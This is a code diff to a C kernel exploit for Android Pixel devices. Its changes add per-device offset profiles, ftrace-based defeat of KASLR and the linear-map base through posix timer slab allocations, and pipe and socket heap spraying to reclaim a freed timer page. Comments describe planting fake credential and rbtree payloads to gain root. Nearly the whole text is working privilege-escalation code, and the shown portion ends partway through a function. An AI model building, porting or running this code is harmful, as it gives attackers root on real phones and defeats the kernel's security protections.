@@ -42,8 +42,36 @@
 #define SOCKBUF 8192
 
 /* All kernel-build-specific constants (sites, cache sizes, struct offsets,
- * link-time symbols) live in offsets.h; only exploit tuning stays here. */
+ * link-time symbols) live in the profile headers; only exploit tuning stays
+ * here. Each device build compiles one payload with its own header. */
+#if defined(PIXEL_PROFILE_PIXEL9)
+#include "offsets_pixel9.h"
+#elif defined(PIXEL_PROFILE_STALLION)
+#include "offsets_stallion.h"
+#elif defined(PIXEL_PROFILE_PIXEL10)
+#include "offsets_pixel10.h"
+#elif defined(PIXEL_PROFILE_PIXEL11)
+#include "offsets_pixel11.h"
+#else
 #include "offsets.h"
+#endif
+
+/*
+ * Base calibration needs the traced timer batch to grow posix_timers_cache,
+ * i.e. to allocate new slab pages whose pfns are emitted by mm_page_alloc.
+ * A cache that still has enough free objects (for example from earlier probe
+ * runs or partial slabs cached on other CPUs) serves the whole traced batch
+ * from existing slabs and emits no page_alloc record at all.  Profiles with
+ * TIMER_SLAB_PRIMER first fill the free objects without tracing, so the
+ * traced batch is forced to allocate fresh slabs.  TIMER_CAL_TRACED is the
+ * number of timers created while tracing.
+ */
+#ifndef TIMER_SLAB_PRIMER
+#define TIMER_SLAB_PRIMER 0
+#endif
+#ifndef TIMER_CAL_TRACED
+#define TIMER_CAL_TRACED 512
+#endif
 
 /* (selinux_state / panic_on_warn / workqueue-UMH constants: offsets.h) */
 /* (umh struct layouts + ROOT_UMH_* page slots: offsets.h) */
@@ -79,6 +107,17 @@ static int g_cred_live;
 static int g_fake_stage;
 static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
+static int g_main_tid;
+static _Atomic int g_pipe_sprayed;
+/*
+ * Slab geometry of posix_timers_cache, learned by calibrate_base() on the
+ * profiles that use the primer path (Pixel 10/11 are order-0 on 6.12).
+ * The legacy path keeps the historical order-1 defaults.
+ */
+static unsigned g_slab_order = 1;
+static unsigned long long g_slab_size = 0x2000ULL;
+static unsigned long long g_slab_mask = 0x1fffULL;
+static int g_slab_calibrated;
 
 static void logf(const char *fmt, ...);
 
@@ -133,12 +172,98 @@ static int wr(const char *p, const char *s)
     close(fd);
     return r < 0 ? -1 : 0;
 }
+static int g_cpus[TRACE_CPUS] = {0};
+static int g_ncpus = 1;
+
+static void init_cpus(void)
+{
+    cpu_set_t mask;
+    int n = 0;
+
+    /*
+     * Prefer the affinity mask this process is actually allowed to use:
+     * Android cpusets can exclude cores that are still online in sysfs.
+     */
+    if (sched_getaffinity(0, sizeof(mask), &mask) == 0)
+    {
+        for (int c = 0; c < TRACE_CPUS; c++)
+            if (CPU_ISSET(c, &mask))
+                g_cpus[n++] = c;
+    }
+    if (!n)
+    {
+        FILE *f = fopen("/sys/devices/system/cpu/online", "r");
+        char buf[256];
+
+        if (f)
+    {
+        if (fgets(buf, sizeof(buf), f))
+            {
+                char *p = buf;
+
+                while (*p && n < TRACE_CPUS)
+                {
+                    char *end;
+                    long a = strtol(p, &end, 10);
+                    long b = a;
+
+                    if (end == p)
+                        break;
+                    p = end;
+                    if (*p == '-')
+                    {
+                        b = strtol(p + 1, &end, 10);
+                        p = end;
+                    }
+                    if (b < a)
+                        b = a;
+                    for (long c = a; c <= b && n < TRACE_CPUS; c++)
+                        if (c >= 0 && c < TRACE_CPUS)
+                            g_cpus[n++] = (int)c;
+                    if (*p == ',')
+                        p++;
+                    else
+                        break;
+                }
+            }
+            fclose(f);
+        }
+    }
+    if (!n)
+    {
+        long nc = sysconf(_SC_NPROCESSORS_CONF);
+
+        if (nc < 1)
+            nc = 1;
+        if (nc > TRACE_CPUS)
+            nc = TRACE_CPUS;
+        for (int i = 0; i < nc; i++)
+            g_cpus[i] = i;
+        n = (int)nc;
+    }
+    g_ncpus = n;
+}
+
+static int cpu_at(int idx)
+{
+    if (g_ncpus < 1)
+        return 0;
+    idx %= g_ncpus;
+    if (idx < 0)
+        idx += g_ncpus;
+    return g_cpus[idx];
+}
+
 static void pin(int cpu)
 {
     cpu_set_t set;
     CPU_ZERO(&set);
     CPU_SET(cpu, &set);
     if (sched_setaffinity(0, sizeof(set), &set)) {
+        /* CPU may have been offlined after init_cpus(): keep the current
+         * all-online affinity instead of killing the payload. */
+        if (errno == EINVAL || errno == ESRCH)
+            return;
         perror("sched_setaffinity");
         _exit(2);
     }
@@ -255,9 +380,10 @@ static int slide_in_range(unsigned long long slide)
  *   kmem_cache_alloc: [i-4] pid, [i] site, [i+8] ptr, [i+16] req, [i+24] alloc
  *   mm_page_alloc/free: [i-8] type, [i-4] pid, [i] pfn, [i+8] order
  */
-static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
-                             unsigned long long *out, int max,
-                             unsigned long long *first_site)
+static int scan_timer_allocs_filtered(const unsigned char *b, size_t n,
+                                      int pid, unsigned long long *out,
+                                      int max, unsigned long long *first_site,
+                                      size_t after)
 {
     /*
      * Identify the k_itimer allocation site dynamically.  The KASLR slide on
@@ -322,6 +448,8 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
             if (site != dom)
                 continue;
             ptr = u64(b, i + 8);
+            if (i <= after)
+                continue;
             if (u64(b, i + 16) != TIMER_ALLOC ||
                 u64(b, i + 24) != TIMER_ALLOC || !is_kernel_ptr(ptr))
                 continue;
@@ -332,6 +460,13 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
         }
         return cnt;
     }
+}
+
+static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
+                             unsigned long long *out, int max,
+                             unsigned long long *first_site)
+{
+    return scan_timer_allocs_filtered(b, n, pid, out, max, first_site, 0);
 }
 
 static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
@@ -400,8 +535,8 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         alloc = u64(b, i + 24);
         if (!is_kernel_ptr(ptr))
             continue;
-        /* task_struct_cachep object_size is sizeof(struct task_struct),
-         * 0x12c0; it is 64-byte aligned so bytes_alloc is the same. */
+        /* task_struct_cachep object_size is the profile's TASK_ALLOC_BYTES
+         * (bytes_req; bytes_alloc is only the same when already aligned). */
         if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES)
             continue;
         *out = ptr;
@@ -418,7 +553,8 @@ static int scan_page_free(const unsigned char *b, size_t n,
 {
     for (size_t i = 8; i + 12 <= n; i += 4)
     {
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
+        if (u64(b, i) != pfn ||
+            (int)u32(b, i + 8) != (int)g_slab_order)
             continue;
         if ((u32(b, i - 8) & 0xffff) == g_t_page_free)
             return 1;
@@ -525,9 +661,9 @@ static int discover_page_types(unsigned char *raw)
 }
 
 /*
- * Vote the linear-map base from the target's timer slabs and same-PID order-1
- * page_alloc pfns.  Partial-slab pairings are noise; the true base wins by
- * roughly one vote per slab.
+ * Vote the linear-map base from the target's timer slabs and same-PID
+ * page_alloc pfns at the cache's slab order.  Partial-slab pairings are
+ * noise; the true base wins by roughly one vote per slab.
  */
 struct base_slot
 {
@@ -554,7 +690,7 @@ static unsigned long long plant_base(const unsigned char *b, size_t n, int pid,
     memset(tab, 0, sizeof(tab));
     for (int i = 0; i < nrec && ns < MAXS; i++)
     {
-        unsigned long long s = ptrs[i] & ~0x1fffULL;
+        unsigned long long s = ptrs[i] & ~g_slab_mask;
         int dup = 0;
 
         for (int j = 0; j < ns; j++)
@@ -571,7 +707,8 @@ static unsigned long long plant_base(const unsigned char *b, size_t n, int pid,
         unsigned long long pfn = u64(b, i);
         int dup = 0;
 
-        if (pfn >= (1ULL << 26) || (int)u32(b, i + 8) != 1 ||
+        if (pfn >= (1ULL << 26) ||
+            (int)u32(b, i + 8) != (int)g_slab_order ||
             u32(b, i - 4) != (unsigned)pid ||
             (u32(b, i - 8) & 0xffff) != g_t_page_alloc)
             continue;
@@ -619,6 +756,231 @@ static unsigned long long plant_base(const unsigned char *b, size_t n, int pid,
     return best_cnt >= 8 ? best_base : 0;
 }
 
+#if TIMER_SLAB_PRIMER > 0
+static int cmp_u64(const void *a, const void *b)
+{
+    unsigned long long x = *(const unsigned long long *)a;
+    unsigned long long y = *(const unsigned long long *)b;
+
+    return (x > y) - (x < y);
+}
+
+/* Hard caps for the calibration scratch arrays (indices must keep c <= 1024). */
+#define CAL_TRACED_MAX 1024
+#define CAL_PFN_MAX 128
+#define CAL_PAIRS_MAX (CAL_TRACED_MAX * CAL_PFN_MAX)
+
+static unsigned long long calibrate_base(unsigned char *raw)
+{
+    static unsigned long long ptrs[CAL_TRACED_MAX];
+    static unsigned long long slabs[CAL_TRACED_MAX];
+    static unsigned long long pfns[CAL_PFN_MAX];
+    static unsigned long long cand[CAL_PAIRS_MAX];
+    unsigned long long timer_site = 0;
+    int primed = 0, made = 0, me = getpid();
+    int c = 0, ns = 0, np = 0;
+    long n, nc = 0;
+
+#if TIMER_CAL_TRACED > CAL_TRACED_MAX
+#error "TIMER_CAL_TRACED exceeds CAL_TRACED_MAX"
+#endif
+    /*
+     * Exhaust any free posix_timers_cache objects before tracing.  These
+     * timers stay allocated for the lifetime of the payload, keeping the
+     * cache's existing slabs full so the traced batch below has to grow the
+     * cache and emit order-1 mm_page_alloc records (pid = us).
+     */
+    if (TIMER_SLAB_PRIMER > 0)
+    {
+        struct sigevent pev;
+
+        memset(&pev, 0, sizeof(pev));
+        pev.sigev_notify = SIGEV_NONE;
+        for (int i = 0; i < TIMER_SLAB_PRIMER; i++)
+        {
+            timer_t t;
+
+            if (timer_create(CLOCK_MONOTONIC, &pev, &t))
+                break;
+            primed++;
+        }
+    }
+
+    trace_start();
+    for (int i = 0; i < TIMER_CAL_TRACED; i++)
+    {
+        struct sigevent ev;
+        timer_t t;
+
+        memset(&ev, 0, sizeof(ev));
+        ev.sigev_notify = SIGEV_NONE;
+        if (timer_create(CLOCK_MONOTONIC, &ev, &t))
+            break;
+        made++;
+    }
+    usleep(3000);
+    trace_stop();
+    n = read_cpu(g_cpu, raw, 32u << 20);
+    if (n <= 0)
+        return 0;
+
+    {
+        unsigned order_cnt[8] = {0};
+        size_t first_off[8], first_alloc_off = (size_t)-1;
+        int best_order = -1, best_ord_cnt = 0;
+        unsigned long long mask;
+        unsigned long long best = 0, bestc = 0;
+
+        for (int o = 0; o < 8; o++)
+            first_off[o] = (size_t)-1;
+        /*
+         * Detect the timer cache's slab order from the page_alloc records
+         * emitted for our pid while creating the traced batch.  Do not
+         * hard-code order 1: some kernels/configs choose another order and
+         * then a hard-coded order filter produces zero pfns.  Also remember
+         * where the first such record sits in the buffer so timer pointers
+         * from pre-existing slabs (before the first new slab allocation)
+         * can be discarded.
+         */
+        for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
+        {
+            unsigned long long pfn = u64(raw, i);
+            unsigned order;
+
+            if (pfn >= (1ULL << 26) ||
+                u32(raw, i - 4) != (unsigned)me ||
+                (u32(raw, i - 8) & 0xffff) != g_t_page_alloc)
+                continue;
+            order = u32(raw, i + 8);
+            if (order < 8)
+            {
+                order_cnt[order]++;
+                if (first_off[order] == (size_t)-1)
+                    first_off[order] = i;
+            }
+        }
+        for (int o = 0; o < 8; o++)
+            if ((int)order_cnt[o] > best_ord_cnt)
+            {
+                best_ord_cnt = (int)order_cnt[o];
+                best_order = o;
+            }
+        if (best_order >= 0)
+            first_alloc_off = first_off[best_order];
+        c = scan_timer_allocs_filtered(raw, (size_t)n, me, ptrs,
+                                       TIMER_CAL_TRACED, &timer_site,
+                                       first_alloc_off);
+        logf("[base-diag] primed=%d made=%d timer_allocs(c)=%d "
+             "order_pfns(o0=%u,o1=%u,o2=%u,o3=%u) page_alloc_id=%u\n",
+             primed, made, c, order_cnt[0], order_cnt[1], order_cnt[2],
+             order_cnt[3], g_t_page_alloc);
+        if (best_order < 0 || best_ord_cnt < 4 || c <= 0)
+            return 0;
+
+        /* Collect unique pfns for the cache's slab order. */
+        for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
+        {
+            unsigned long long pfn = u64(raw, i);
+            int dup = 0;
+
+            if (np >= CAL_PFN_MAX || pfn >= (1ULL << 26) ||
+                u32(raw, i + 8) != (unsigned)best_order ||
+                u32(raw, i - 4) != (unsigned)me ||
+                (u32(raw, i - 8) & 0xffff) != g_t_page_alloc)
+                continue;
+            for (int j = 0; j < np; j++)
+                if (pfns[j] == pfn)
+                {
+                    dup = 1;
+                    break;
+                }
+            if (!dup)
+                pfns[np++] = pfn;
+        }
+        mask = ((unsigned long long)PAGE << best_order) - 1;
+        for (int i = 0; i < c; i++)
+        {
+            unsigned long long slab = ptrs[i] & ~mask;
+            int dup = 0;
+
+            for (int j = 0; j < ns; j++)
+                if (slabs[j] == slab)
+                {
+                    dup = 1;
+                    break;
+                }
+            if (!dup)
+                slabs[ns++] = slab;
+        }
+        /*
+         * Pair every distinct timer slab with every page pfn of the same
+         * order.  Only timer allocations after the first traced slab
+         * page_alloc are kept, so the virtual slab set is exactly the
+         * translation of the pfn set by the linear-map base.  The correct
+         * translation matches every slab; any other offset matches at most
+         * ns-1, so the peak is unique.
+         */
+        for (int i = 0; i < ns; i++)
+            for (int j = 0; j < np && nc < CAL_PAIRS_MAX; j++)
+                cand[nc++] = slabs[i] - (pfns[j] << 12);
+        if (nc <= 0)
+            return 0;
+        qsort(cand, (size_t)nc, sizeof(cand[0]), cmp_u64);
+        int max_hits = 0;
+        for (long i = 0; i < nc;)
+        {
+            long j = i + 1;
+
+            while (j < nc && cand[j] == cand[i])
+                j++;
+            if ((unsigned long long)(j - i) > bestc)
+            {
+                bestc = (unsigned long long)(j - i);
+                best = cand[i];
+                max_hits = 1;
+            }
+            else if ((unsigned long long)(j - i) == bestc)
+                max_hits++;
+            i = j;
+        }
+        logf("[base] made=%d best=%#llx count=%llu slabs=%d pfns=%d "
+             "slab_order=%d\n",
+             made, best, bestc, ns, np, best_order);
+        logf("[profile] observed timer site=%#llx expected=%#llx delta=%#llx\n",
+             timer_site, STATIC_TIMER_SITE, timer_site - STATIC_TIMER_SITE);
+        if (timer_site < STATIC_TIMER_SITE)
+            return 0;
+        g_slide = timer_site - STATIC_TIMER_SITE;
+        if (!slide_in_range(g_slide))
+        {
+            logf("[profile] timer slide=%#llx outside KASLR range [%#llx,%#llx)\n",
+                 g_slide, KASLR_MIN_SLIDE, KASLR_MAX_SLIDE);
+            return 0;
+        }
+        logf("[profile] timer site=%#llx slide=%#llx (candidate)\n",
+             timer_site, g_slide);
+        if (best_order > 1)
+        {
+            logf("[-] posix_timers_cache slab order=%d unsupported\n",
+                 best_order);
+            return 0;
+        }
+        if (bestc < 2 || bestc + 1 < (unsigned long long)ns || max_hits != 1)
+        {
+            logf("[-] ambiguous base vote bestcount=%llu slabs=%d peaks=%d\n",
+                 bestc, ns, max_hits);
+            return 0;
+        }
+        g_slab_order = (unsigned)best_order;
+        g_slab_size = (unsigned long long)PAGE << best_order;
+        g_slab_mask = g_slab_size - 1;
+        g_slab_calibrated = 1;
+        logf("[base] slab_size=%#llx slab_order=%u\n",
+             g_slab_size, g_slab_order);
+        return best;
+    }
+}
+#else
 static unsigned long long calibrate_base(unsigned char *raw)
 {
     unsigned long long hist[64] = {0}, hcnt[64] = {0};
@@ -713,6 +1075,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
         return bestc >= 4 ? best : 0;
     }
 }
+#endif
 
 static void kick_rss(void)
 {
@@ -799,7 +1162,7 @@ static int locker_fn(void *x)
     int prot = PROT_NONE;
     unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
     (void)x;
-    pin(slot ? 3 : 1);
+    pin(cpu_at(slot ? 3 : 1));
     while (!atomic_load(&g_go))
         sched_yield();
     atomic_fetch_add(&g_locker_started, 1);
@@ -814,7 +1177,7 @@ static int killer_fn(void *x)
 {
     int tid, tgid;
     (void)x;
-    pin(2);
+    pin(cpu_at(2));
     while (!(tid = atomic_load(&g_exec_tid)))
         sched_yield();
     tgid = atomic_load(&g_target_tgid);
@@ -849,7 +1212,7 @@ static void *exec_thread(void *x)
     char *const argv[] = {(char *)"", NULL};
     char *const envp[] = {NULL};
     (void)x;
-    pin(2);
+    pin(cpu_at(2));
     prctl(PR_SET_NAME, "yexec", 0, 0, 0);
     memset(&ev_none, 0, sizeof(ev_none));
     ev_none.sigev_notify = SIGEV_NONE;
@@ -902,7 +1265,7 @@ static void run_target(void)
     pthread_t th;
     sigset_t set;
     atomic_store(&g_target_tgid, (int)getpid());
-    pin(2);
+    pin(cpu_at(2));
     if (prepare_fragmented_range())
         _exit(110);
     for (int i = 0; i < LOCKERS; i++)
@@ -1013,9 +1376,17 @@ static void build_payload(unsigned char *buf, size_t off,
      * cred.  A memset-0 remainder is safe: rb_next() on a zeroed node
      * returns NULL, so the posix-cpu-timers exit loop still terminates.
      */
-    memset(buf, 0, SOCKBUF);
+    memset(buf, 0, (size_t)g_slab_size);
     *(unsigned long long *)(buf + off + 0x00) = parent;
     *(unsigned long long *)(buf + off + 0x10) = target;
+}
+
+static unsigned long long mode4_parent(unsigned long long page, size_t off)
+{
+    if (g_slab_size >= 0x2000ULL)
+        return page + 0x1000;
+    /* 4 KiB page: pick a side-effect slot away from the node/cred overlay. */
+    return page + (off >= 0x800 ? 0x400 : 0xc00);
 }
 
 struct plant_res
@@ -1112,8 +1483,13 @@ static void repair_zombie(pid_t z, unsigned long long ztask,
                 break;
         }
         if (ok)
-            want = (unsigned int)((((r.A - 0x78) & ~0x1fffULL) + 0x1000) &
-                                  0xffffffffULL);
+        {
+            unsigned long long v = r.A - 0x78;
+            unsigned long long pg = v & ~g_slab_mask;
+            size_t off = (size_t)((v & g_slab_mask) + 0x78);
+
+            want = (unsigned int)(mode4_parent(pg, off) & 0xffffffffULL);
+        }
         got = ok ? read_loginuid(z) : -1;
         if (!ok || got != (long)want)
         {
@@ -1219,7 +1595,9 @@ static int stage_write(unsigned long long target, int mode,
  * thousand post writes are plenty of margin -- 20000 just churned 1.6GB of
  * skbs per plant and cost seconds across the chain. */
 #define SPRAY_POST 3000
+#define ORDER0_HOLD_MS 200
 #define PIPE_SPRAY_N 128
+#define PIPE_SPRAY_MAX 512
 #define PIPE_PAGES_PER 4
 static _Atomic int g_burst, g_burst2, g_stop_spray;
 static int g_pool[SPRAY_SOCKS][2];  /* zero-mode plants; drained each time */
@@ -1243,30 +1621,66 @@ static void ensure_pool(void)
 
     if (g_pool_n)
         return;
-    for (int i = 0; i < SPRAY_SOCKS; i++)
+    if (g_slab_order == 0)
     {
-        if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_pool[i]))
-            break;
-        setsockopt(g_pool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
-        setsockopt(g_pool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
-        g_pool_n++;
+        /*
+         * On an order-0 slab a 4 KiB pipe write allocates exactly one
+         * order-0 page holding our payload and no skb/kmalloc companion
+         * allocations, so every page_alloc from a spray thread is payload.
+         * Store [0]=write end, [1]=read end to match the socket side.
+         */
+        for (int i = 0; i < SPRAY_SOCKS; i++)
+        {
+            int fds[2];
+
+            if (pipe(fds))
+                break;
+            fcntl(fds[1], F_SETFL, O_NONBLOCK);
+            fcntl(fds[0], F_SETFL, O_NONBLOCK);
+            g_pool[i][0] = fds[1];
+            g_pool[i][1] = fds[0];
+            g_pool_n++;
+        }
+        for (int i = 0; i < SPRAY_SOCKS; i++)
+        {
+            int fds[2];
+
+            if (pipe(fds))
+                break;
+            fcntl(fds[1], F_SETFL, O_NONBLOCK);
+            fcntl(fds[0], F_SETFL, O_NONBLOCK);
+            g_fpool[i][0] = fds[1];
+            g_fpool[i][1] = fds[0];
+            g_fpool_n++;
+        }
     }
-    /*
-     * Separate pool for the mode-2 fake-cred plant: its reclaimed page holds
-     * the fake cred that task->cred points at, so it must never be drained
-     * once the plant succeeds.  Every later zero-mode plant drains only
-     * g_pool.
-     */
-    for (int i = 0; i < SPRAY_SOCKS; i++)
+    else
     {
-        if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_fpool[i]))
-            break;
-        setsockopt(g_fpool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
-        setsockopt(g_fpool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
-        g_fpool_n++;
+        for (int i = 0; i < SPRAY_SOCKS; i++)
+        {
+            if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_pool[i]))
+                break;
+            setsockopt(g_pool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+            setsockopt(g_pool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
+            g_pool_n++;
+        }
+        /*
+         * Separate pool for the mode-2 fake-cred plant: its reclaimed page
+         * holds the fake cred that task->cred points at, so it must never be
+         * drained once the plant succeeds.  Every later zero-mode plant
+         * drains only g_pool.
+         */
+        for (int i = 0; i < SPRAY_SOCKS; i++)
+        {
+            if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_fpool[i]))
+                break;
+            setsockopt(g_fpool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+            setsockopt(g_fpool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
+            g_fpool_n++;
+        }
     }
     if (!g_pool_n)
-        park_forever("no spray sockets");
+        park_forever("no spray pool");
 }
 
 static void ensure_raw(void)
@@ -1311,7 +1725,8 @@ static int scan_page_alloc_ours(const unsigned char *b, size_t n,
     {
         int pid;
 
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
+        if (u64(b, i) != pfn ||
+            (int)u32(b, i + 8) != (int)g_slab_order)
             continue;
         if ((u32(b, i - 8) & 0xffff) != g_t_page_alloc)
             continue;
@@ -1319,6 +1734,9 @@ static int scan_page_alloc_ours(const unsigned char *b, size_t n,
         for (int j = 0; j < SPRAY_THREADS; j++)
             if (pid == atomic_load(&g_spray_tids[j]))
                 return 1;
+        if (g_slab_order == 0 && atomic_load(&g_pipe_sprayed) &&
+            pid == g_main_tid)
+            return 1;
     }
     return 0;
 }
@@ -1331,7 +1749,7 @@ static int scan_page_alloc_ours(const unsigned char *b, size_t n,
  * node.  Copy a whole page with the fake node at the node's 4KB offset into
  * each pipe buffer.
  */
-static int g_pspray[PIPE_SPRAY_N][2];
+static int g_pspray[PIPE_SPRAY_MAX][2];
 static int g_npspray;
 
 /*
@@ -1370,6 +1788,33 @@ static void dump_victim_trace(unsigned long long pfn)
     */
 }
 
+static void pipe_spray_page(const unsigned char *page)
+{
+    if (g_slab_order == 0)
+        atomic_store(&g_pipe_sprayed, 1);
+    /* Create the pipes once; later calls only append pages (a full pipe
+     * just returns EAGAIN, and re-calling pipe() on the same slot would
+     * leak the old fds and their kernel pages). */
+    int pn = g_slab_order == 0 ? PIPE_SPRAY_MAX : PIPE_SPRAY_N;
+    int pp = g_slab_order == 0 ? PIPE_PAGES_PER * 2 : PIPE_PAGES_PER;
+
+    if (!g_npspray)
+    {
+        for (int i = 0; i < pn; i++)
+        {
+            if (pipe(g_pspray[i]))
+                break;
+            fcntl(g_pspray[i][1], F_SETFL, O_NONBLOCK);
+            fcntl(g_pspray[i][0], F_SETFL, O_NONBLOCK);
+            g_npspray++;
+        }
+    }
+    for (int i = 0; i < g_npspray; i++)
+        for (int k = 0; k < pp; k++)
+            if (write(g_pspray[i][1], page, 4096) != 4096)
+                break;
+}
+
 static void pipe_spray(unsigned node_off, unsigned long long target)
 {
     unsigned char page[4096];
@@ -1384,24 +1829,7 @@ static void pipe_spray(unsigned node_off, unsigned long long target)
         node[1] = 0;
         node[2] = target;
     }
-    /* Create the pipes once; later calls only append pages (a full pipe
-     * just returns EAGAIN, and re-calling pipe() on the same slot would
-     * leak the old fds and their kernel pages). */
-    if (!g_npspray)
-    {
-        for (int i = 0; i < PIPE_SPRAY_N; i++)
-        {
-            if (pipe(g_pspray[i]))
-                break;
-            fcntl(g_pspray[i][1], F_SETFL, O_NONBLOCK);
-            fcntl(g_pspray[i][0], F_SETFL, O_NONBLOCK);
-            g_npspray++;
-        }
-    }
-    for (int i = 0; i < g_npspray; i++)
-        for (int k = 0; k < PIPE_PAGES_PER; k++)
-            if (write(g_pspray[i][1], page, 4096) != 4096)
-                break;
+    pipe_spray_page(page);
 }
 
 /*
@@ -1421,9 +1849,18 @@ static void drain_spray(int fake)
     {
         ssize_t rd;
 
-        do
-            rd = recv(pool[i][1], sink, sizeof(sink), MSG_DONTWAIT);
-        while (rd > 0);
+        if (g_slab_order == 0)
+        {
+            do
+                rd = read(pool[i][1], sink, sizeof(sink));
+            while (rd > 0);
+        }
+        else
+        {
+            do
+                rd = recv(pool[i][1], sink, sizeof(sink), MSG_DONTWAIT);
+            while (rd > 0);
+        }
     }
     if (!fake)
     {
@@ -1443,28 +1880,129 @@ static void *spray_thread(void *x)
     struct spray_arg *a = x;
     int w = 0;
 
+    int pre = g_slab_order == 0 ? SPRAY_PRE * 2 : SPRAY_PRE;
+    int post = g_slab_order == 0 ? SPRAY_POST * 2 : SPRAY_POST;
+
     atomic_store(&g_spray_tids[a->idx], (int)syscall(SYS_gettid));
-    pin(a->cpu);
+    pin(cpu_at(a->cpu));
     while (!atomic_load(&g_burst) && !atomic_load(&g_stop_spray))
         usleep(200);
     if (atomic_load(&g_stop_spray))
         return NULL;
+    if (g_slab_order == 0)
+    {
+        /*
+         * Lazy RCU (rcu_nocbs=all + enable_rcu_lazy on 6.12 Pixel) can delay
+         * the k_itimer slab free by seconds, so a one-shot burst exhausts
+         * its pipe pool before the victim page is freed.  Keep allocating
+         * order-0 payload pages for the whole scan window by filling each
+         * pipe, holding it for ORDER0_HOLD_MS, then draining/refilling it.
+         * The hold keeps a just-reclaimed victim page alive well past the
+         * main loop's trace scan, so hit detection fires before recycling.
+         */
+        int sc = a->sock_count;
+        int *qidx = malloc(sizeof(int) * (size_t)sc);
+        long *qtime = malloc(sizeof(long) * (size_t)sc);
+        unsigned char *sink = malloc(65536);
+        int head = 0, qn = 0, next = 0;
+
+        if (!sc || !qidx || !qtime || !sink)
+        {
+            free(qidx); free(qtime); free(sink);
+            return NULL;
+        }
+        while (!atomic_load(&g_stop_spray))
+        {
+            if (qn < sc)
+            {
+                int s = next;
+                int k = a->sock_first + s;
+                int wrote = 0;
+
+                next++;
+                if (next >= sc)
+                    next = 0;
+                for (int pp = 0; pp < 64; pp++)
+                {
+                    ssize_t rr = write(a->pool[k][0], a->payload,
+                                       (size_t)g_slab_size);
+
+                    if (rr != (ssize_t)g_slab_size)
+                        break;
+                    wrote++;
+                }
+                if (wrote > 0)
+                {
+                    int slot = head + qn;
+
+                    if (slot >= sc)
+                        slot -= sc;
+                    qidx[slot] = s;
+                    qtime[slot] = now_ms();
+                    qn++;
+                    continue;
+                }
+            }
+            if (qn > 0)
+            {
+                long now = now_ms();
+
+                if (now - qtime[head] >= ORDER0_HOLD_MS)
+                {
+                    int s = qidx[head];
+                    int k = a->sock_first + s;
+                    ssize_t rd;
+
+                    head++;
+                    if (head >= sc)
+                        head = 0;
+                    qn--;
+                    do
+                        rd = read(a->pool[k][1], sink, 65536);
+                    while (rd > 0);
+                    for (int pp = 0; pp < 64; pp++)
+                    {
+                        ssize_t rr = write(a->pool[k][0], a->payload,
+                                           (size_t)g_slab_size);
+
+                        if (rr != (ssize_t)g_slab_size)
+                            break;
+                    }
+                    {
+                        int slot = head + qn;
+
+                        if (slot >= sc)
+                            slot -= sc;
+                        qidx[slot] = s;
+                        qtime[slot] = now_ms();
+                        qn++;
+                    }
+                    continue;
+                }
+            }
+            usleep(50);
+        }
+        free(qidx);
+        free(qtime);
+        free(sink);
+        return NULL;
+    }
     /* Phase 1 runs before the target execs; it catches an early free. */
-    while (!atomic_load(&g_stop_spray) && w < SPRAY_PRE)
+    while (!atomic_load(&g_stop_spray) && w < pre)
     {
         int k = a->sock_first + (w % a->sock_count);
 
-        (void)write(a->pool[k][0], a->payload, SOCKBUF);
+        (void)write(a->pool[k][0], a->payload, (size_t)g_slab_size);
         w++;
     }
     /* Phase 2 is released when the parent sees the victim page free. */
     while (!atomic_load(&g_burst2) && !atomic_load(&g_stop_spray))
         sched_yield();
-    while (!atomic_load(&g_stop_spray) && w < SPRAY_PRE + SPRAY_POST)
+    while (!atomic_load(&g_stop_spray) && w < pre + post)
     {
         int k = a->sock_first + (w % a->sock_count);
 
-        (void)write(a->pool[k][0], a->payload, SOCKBUF);
+        (void)write(a->pool[k][0], a->payload, (size_t)g_slab_size);
         w++;
     }
     return NULL;
@@ -1476,6 +2014,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
 {
     unsigned long long ptrs[NTIMERS];
     unsigned long long pfn = 0, slab_pfn = 0;
+    if (!g_main_tid)
+        g_main_tid = (int)syscall(SYS_gettid);
+    atomic_store(&g_pipe_sprayed, 0);
     unsigned char *payload = NULL;
     pthread_t th[SPRAY_THREADS];
     struct spray_arg args[SPRAY_THREADS];
@@ -1525,6 +2066,40 @@ static void run_plant(unsigned long long target, int tag, int mode,
         trace_stop();
         return;
     }
+    /*
+     * Capture T's task_struct allocation now, while the child is paused
+     * before the 4096 timer_create storm.  Waiting for the timer loop risks
+     * the fork record being overwritten in the per-CPU ring buffer on a busy
+     * device, which previously left T_task=0 and the zombie unrepairable.
+     */
+    unsigned long long T_task = 0;
+    int task_clones = 0;
+    {
+        long n0 = read_cpu(g_cpu, raw, 48u << 20);
+
+        if (n0 > 0)
+        {
+            /*
+             * The fork leader is replaced by exec_thread during the target's
+             * non-leader execve (de_thread release_task()s the old leader),
+             * so the task_struct that survives as the zombie is exec_thread's
+             * one.  All helpers + exec_thread are cloned by the child itself
+             * (trace pid = T), and exec_thread is the last clone.
+             */
